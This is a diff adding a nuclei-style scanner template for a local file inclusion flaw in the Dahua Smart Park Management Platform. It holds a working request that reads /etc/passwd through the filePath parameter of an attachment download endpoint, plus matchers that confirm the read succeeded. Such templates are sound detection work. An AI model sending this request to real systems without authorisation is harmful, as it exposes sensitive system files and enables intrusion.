@@ -1,0 +1,35 @@
+id: dahua-wpms-lfi
+name: Dahua Smart Park Management Platform - Arbitary File Read
+author: DhiyaneshDk
+severity: high
+description: Dahua Smart Park Management Platform is vulnerable to Local File Inclusion.
+tags:
+- lfi
+- dahua
+- wpms
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/uRhVl2XC5fTNKO8eDFFebA
+- https://github.com/Vme18000yuan/FreePOC/blob/master/poc/pocsuite/dahua_zhyq_attachment_fileread.py
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /portal/itc/attachment_downloadByUrlAtt.action?filePath=file:/etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    words:
+    - filename=passwd
+    case-insensitive: true
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
